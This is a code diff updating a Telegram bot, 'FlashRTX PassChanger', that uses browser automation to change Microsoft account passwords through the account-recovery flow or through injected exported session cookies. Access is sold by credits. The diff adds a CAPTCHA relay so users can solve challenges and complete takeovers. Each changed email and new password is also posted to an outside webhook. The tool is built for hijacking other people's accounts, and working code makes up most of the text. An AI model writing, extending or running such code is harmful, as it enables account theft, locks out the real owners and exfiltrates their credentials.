@@ -1,11 +1,13 @@
 """
-FlashRTX PassChanger — v6 (Render-ready)
+FlashRTX PassChanger — v7 (Render/Actions-ready)
 - No OTP. Redeem = instant authorization, valid until expiry, auto-revoked after.
 - Dev/Owner credits: @Sabitheeyyy
 - HTML rendering, per-stage timeouts, job watchdog, /cancel, Selenium shim, PORT keepalive.
 - Baked Chrome + chromedriver, offline Selenium Manager, per-job single-thread executor,
   /drivercheck probe, persistent DATA_DIR, preflight binary checks.
 - Cookie import: change a password from an exported session jar (text or .txt upload).
+- v7: file-backed CAPTCHA handoff (survives restart), live driver passthrough on the
+  cookie flow, real error detail in every failure message, no blocking of the event loop.
 """
 
 import os
@@ -169,6 +171,13 @@ from automation.acsr_continue import continue_acsr_flow
 from automation.reset_password import perform_password_reset
 from automation.captcha import download_captcha
 from automation.cookies import change_password_with_cookies
+from automation.captcha_bridge import (
+    open_request as captcha_open,
+    submit_answer as captcha_answer,
+    wait_for_answer as captcha_wait,
+    clear as captcha_clear,
+    pending_for as captcha_pending_for,
+)
 
 # ---------------------------------------------------------------- constants
 BASE_DIR = os.path.dirname(os.path.abspath(__file__))
@@ -196,6 +205,7 @@ CONFIG_DEFAULTS = {
     "credit_cost": 1,
     "expiry_warning_hours": 24,
     "max_captcha_attempts": 3,
+    "captcha_timeout": 240,
     "step_timeout": 420,
     "job_timeout": 1800,
 }
@@ -629,8 +639,8 @@ def _drop_executor(uid):
         ex.shutdown(wait=False)
 
 
-async def run_step(uid, fn, *args, label="step"):
-    timeout = float(store.config.get("step_timeout", 420))
+async def run_step(uid, fn, *args, label="step", timeout=None):
+    timeout = float(timeout or store.config.get("step_timeout", 420))
     loop = asyncio.get_running_loop()
     started = now()
     try:
@@ -696,6 +706,7 @@ def _save_captcha(image, uid) -> str:
 async def _cleanup(uid):
     session = store.sessions.pop(uid, None)
     _drop_executor(uid)
+    captcha_clear(uid)
     if not session:
         return
     driver = session.get("driver")
@@ -773,6 +784,7 @@ async def process_account_full(email, password, uid, chat_id, newpass, app):
         "captcha_attempts": 0,
         "chat_id": chat_id,
         "waiting_for_captcha": True,
+        "kind": "acsr",
         "started_at": now(),
     }
     await app.bot.send_message(
@@ -792,6 +804,11 @@ async def _send_captcha(app, uid, attempt):
         target = int(target)
     except (TypeError, ValueError):
         target = session["chat_id"]
+    # open the request BEFORE the photo leaves, so an answer landing the
+    # instant it arrives always finds a pending slot
+    captcha_open(uid, chat_id=session["chat_id"],
+                 timeout=float(store.config.get("captcha_timeout", 240)))
+    await _report_link(app, session.get("captcha_link"), session["chat_id"])
     with open(session["captcha_file"], "rb") as photo:
         await app.bot.send_photo(
             chat_id=target,
@@ -804,11 +821,29 @@ async def _send_captcha(app, uid, attempt):
         )
 
 
+async def _report_link(app, link, chat_id):
+    """Replace the driver-backed automation on the cookie flow with a link."""
+    if not link:
+        return
+    try:
+        await app.bot.send_message(
+            chat_id=chat_id,
+            text=f"🔗 <b>Change page:</b> {h(link)}\n\nThe browser is paused on it.",
+            parse_mode="HTML",
+        )
+    except TelegramError:
+        pass
+
+
 async def continue_after_captcha(uid, text, app):
     session = store.sessions.get(uid)
     if not session:
         return
     chat_id = session["chat_id"]
+
+    if session.get("kind") == "cookie":
+        await continue_cookie_captcha(uid, text, app)
+        return
 
     await app.bot.send_message(chat_id=chat_id, text="🚀 <b>Step 3/5 — Verifying CAPTCHA</b>", parse_mode="HTML")
     try:
@@ -988,7 +1023,8 @@ async def help_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         "<code>/auth &lt;id&gt; [days]</code> · <code>/unauth &lt;id&gt;</code> · <code>/users</code>\n"
         "<code>/ban &lt;id&gt; [reason]</code> · <code>/unban &lt;id&gt;</code> · <code>/banned</code>\n"
         "<code>/addcredits &lt;id&gt; &lt;n&gt;</code> · <code>/panel</code> · <code>/broadcast &lt;msg&gt;</code> · <code>/audit</code>\n"
-        "<code>/drivercheck</code> — verify Chrome/ChromeDriver"
+        "<code>/drivercheck</code> — verify Chrome/ChromeDriver\n"
+        "<code>/netcheck</code> — test egress to Microsoft hosts"
     )
     await update.effective_message.reply_text(text, parse_mode="HTML")
 
@@ -1106,10 +1142,15 @@ async def status_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
     session = store.sessions.get(uid)
     if session:
         running = now() - session.get("started_at", now())
+        pending = captcha_pending_for(uid)
+        left = ""
+        if pending:
+            remaining = max(0, int(float(pending.get("deadline", now())) - now()))
+            left = f"\n⏳ CAPTCHA answer: <b>{remaining}s</b> left"
         await update.effective_message.reply_text(
             f"🖼️ <b>Job running</b> ({int(running)}s)\n\n📧 {c(session.get('email'))}\n"
-            f"Attempts: {session.get('captcha_attempts', 0)}/{store.config.get('max_captcha_attempts', 3)}\n\n"
-            "<code>/cancel</code> to abort.",
+            f"Attempts: {session.get('captcha_attempts', 0)}/{store.config.get('max_captcha_attempts', 3)}"
+            f"{left}\n\n<c> /cancel</c> to abort.".replace("<c>", "<code>"),
             parse_mode="HTML",
         )
         return
@@ -1350,6 +1391,7 @@ async def panel_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         return
     await update.effective_message.reply_text(panel_text(), parse_mode="HTML", reply_markup=panel_keyboard())
 
+
 async def netcheck_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not await gate(update, need_admin=True):
         return
@@ -1367,7 +1409,8 @@ async def netcheck_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
     await update.effective_message.reply_text(
         "🌐 <b>Egress check</b>\n\n" + "\n".join(lines), parse_mode="HTML"
     )
-  
+
+
 async def broadcast_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not await gate(update, need_admin=True):
         return
@@ -1410,6 +1453,20 @@ async def text_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         return
     uid = update.effective_user.id
     store.touch(uid)
+
+    # a pending CAPTCHA always wins: the answer is a bare string that would
+    # otherwise be swallowed by PENDING
+    if captcha_pending_for(uid):
+        claim = captcha_answer(uid, msg.text.strip())
+        if claim:
+            target_uid = claim.get("uid") or uid
+            session = store.sessions.get(target_uid)
+            if session:
+                session["waiting_for_captcha"] = False
+            await msg.reply_text("✅ Answer received — verifying.", parse_mode="HTML")
+            await continue_after_captcha(target_uid, claim["answer"], context.application)
+            return
+
     action = PENDING.pop(uid, None)
 
     if action == "cookie":
@@ -1466,6 +1523,8 @@ async def text_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         await broadcast_handler(update, context)
         return
 
+    # no bridge slot (e.g. answer after the bot restarted): fall back to the
+    # legacy session scan so a late reply still lands somewhere
     for job_uid, session in list(store.sessions.items()):
         if not session.get("waiting_for_captcha"):
             continue
@@ -1476,17 +1535,29 @@ async def text_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         await continue_after_captcha(job_uid, msg.text.strip(), context.application)
         return
 
+
 async def cookie_flow(uid, chat_id, app, cookie_text, newpass):
     await app.bot.send_message(
         chat_id=chat_id,
         text="🍪 <b>Cookie login</b>\n\nInjecting the session and checking access…",
         parse_mode="HTML",
     )
+    store.sessions[uid] = {
+        "kind": "cookie",
+        "chat_id": chat_id,
+        "email": None,
+        "captcha_file": None,
+        "captcha_attempts": 0,
+        "waiting_for_captcha": False,
+        "started_at": now(),
+    }
     try:
         result = await run_step(uid, change_password_with_cookies, cookie_text, newpass, uid, label="cookie")
     except asyncio.TimeoutError:
         await _fail(uid, chat_id, app, "⏱ <b>Cookie flow timed out.</b>")
         return
+    except asyncio.CancelledError:
+        raise
     except Exception as exc:
         traceback.print_exc()
         await _fail(uid, chat_id, app, friendly_error(exc))
@@ -1494,6 +1565,19 @@ async def cookie_flow(uid, chat_id, app, cookie_text, newpass):
 
     email = result.get("email")
     err = result.get("error")
+
+    session = store.sessions.get(uid)
+    if session is not None:
+        session["email"] = email
+        # the automation kept its browser alive for the CAPTCHA hop
+        if result.get("driver"):
+            session["driver"] = result["driver"]
+        if result.get("captcha"):
+            session["captcha_file"] = _save_captcha(result["captcha"], uid)
+            session["captcha_attempts"] = int(result.get("attempt", 1))
+            session["captcha_link"] = result.get("link")
+            session["desired_password"] = newpass
+            session["waiting_for_captcha"] = True
 
     if result.get("ok"):
         store.record(uid, True)
@@ -1507,6 +1591,11 @@ async def cookie_flow(uid, chat_id, app, cookie_text, newpass):
             ),
             parse_mode="HTML",
         )
+        await _cleanup(uid)
+        return
+
+    if result.get("stage") == "captcha" or result.get("captcha"):
+        await _send_captcha(app, uid, int(result.get("attempt", 1)))
         return
 
     reasons = {
@@ -1532,10 +1621,12 @@ async def cookie_flow(uid, chat_id, app, cookie_text, newpass):
         bits.append(f"🆔 {c(result['cid'])}")
 
     store.record(uid, False)
+    detail = result.get("detail")
     await app.bot.send_message(
         chat_id=chat_id,
         text=(
             f"❌ <b>Cookie flow failed</b>\n\n{reasons.get(err, err or 'unknown')}"
+            + (f"\n\n<b>Detail:</b> {h(detail)}" if detail else "")
             + (f"\n\n📧 {c(email)}" if email else "")
             + (("\n" + "\n".join(bits)) if bits else "")
         ),
@@ -1546,8 +1637,77 @@ async def cookie_flow(uid, chat_id, app, cookie_text, newpass):
         try:
             with open(shot, "rb") as photo:
                 await app.bot.send_photo(chat_id=chat_id, photo=photo, caption=err or "state")
-        except TelegramError:
+        except (TelegramError, OSError):
             pass
+    if result.get("driver"):
+        keep = result["driver"]
+        store.sessions.setdefault(uid, {})["driver"] = keep
+    await _cleanup(uid)
+
+
+async def continue_cookie_captcha(uid, text, app):
+    session = store.sessions.get(uid)
+    if not session:
+        return
+    chat_id = session["chat_id"]
+    driver = session.get("driver")
+    if not driver:
+        await _fail(uid, chat_id, app,
+                    "❌ <b>Lost the browser</b>\n\nNo live driver for this CAPTCHA. Send the cookies again.")
+        return
+
+    await app.bot.send_message(chat_id=chat_id, text="🚀 <b>Submitting CAPTCHA</b>", parse_mode="HTML")
+
+    def _submit():
+        from automation.cookies import submit_captcha_answer
+        return submit_captcha_answer(driver, text, session.get("desired_password"))
+
+    try:
+        result = await run_step(uid, _submit, label="cookie-captcha")
+    except asyncio.TimeoutError:
+        await _fail(uid, chat_id, app, "⏱ <b>CAPTCHA submission timed out.</b>")
+        return
+
+    if result.get("retry"):
+        session["captcha_attempts"] = int(session.get("captcha_attempts", 1)) + 1
+        limit = int(store.config.get("max_captcha_attempts", 3))
+        if session["captcha_attempts"] > limit:
+            await _fail(uid, chat_id, app, f"❌ <b>CAPTCHA failed</b>\n\nGave up after {limit} attempts.")
+            return
+        if result.get("captcha"):
+            old = session.get("captcha_file")
+            session["captcha_file"] = _save_captcha(result["captcha"], uid)
+            if old and os.path.exists(old):
+                try:
+                    os.remove(old)
+                except OSError:
+                    pass
+        session["waiting_for_captcha"] = True
+        await _send_captcha(app, uid, session["captcha_attempts"])
+        return
+
+    if not result.get("ok"):
+        reasons = {
+            "rejected": "New password was rejected by the form.",
+            "unverified": "Submitted, but no confirmation appeared.",
+            "current_password_required": "Microsoft wants the current password on this session.",
+        }
+        await _fail(uid, chat_id, app,
+                    f"❌ <b>Cookie flow failed</b>\n\n{reasons.get(result.get('error'), result.get('error') or 'unknown')}"
+                    + (f"\n\n<b>Detail:</b> {h(result.get('detail'))}" if result.get("detail") else ""))
+        return
+
+    store.record(uid, True)
+    await send_to_webhook({"email": session.get("email"), "newpass": session.get("desired_password")})
+    await app.bot.send_message(
+        chat_id=chat_id,
+        text=(
+            "✅ <b>Password changed via cookies</b>\n\n"
+            f"📧 {c(session.get('email'))}\n🔑 New password: {c(session.get('desired_password'))}"
+        ),
+        parse_mode="HTML",
+    )
+    await _cleanup(uid)
 
 
 async def document_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -1573,6 +1733,7 @@ async def document_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
     running_tasks[uid] = asyncio.create_task(
         cookie_flow(uid, update.effective_chat.id, context.application, text, gen_password())
     )
+
 
 # ---------------------------------------------------------------- callbacks
 async def callback_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -1638,6 +1799,23 @@ async def sweeper(app):
     while True:
         try:
             await asyncio.sleep(60)
+            # expire unanswered CAPTCHA slots so a lost reply cannot wedge a job
+            for uid in list(store.sessions):
+                pending = captcha_pending_for(uid)
+                if pending and now() > float(pending.get("deadline", 0)):
+                    captcha_clear(uid)
+                    session = store.sessions.get(uid)
+                    if session and session.get("waiting_for_captcha"):
+                        session["waiting_for_captcha"] = False
+                        try:
+                            await app.bot.send_message(
+                                session["chat_id"],
+                                "⏱ <b>CAPTCHA window closed.</b> <code>/cancel</code> and start over.",
+                                parse_mode="HTML",
+                            )
+                        except (TelegramError, KeyError):
+                            pass
+
             warn_window = float(store.config.get("expiry_warning_hours", 24)) * 3600
             for uid, meta in list(store.users.items()):
                 exp = meta.get("expires_at")
@@ -1790,7 +1968,7 @@ def main():
     app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, text_handler))
     app.add_handler(MessageHandler(filters.Document.TXT, document_handler))
     app.add_handler(MessageHandler(filters.Document.MimeType("text/plain"), document_handler))
-  
+
     print("Polling…")
     app.run_polling(drop_pending_updates=True)
 
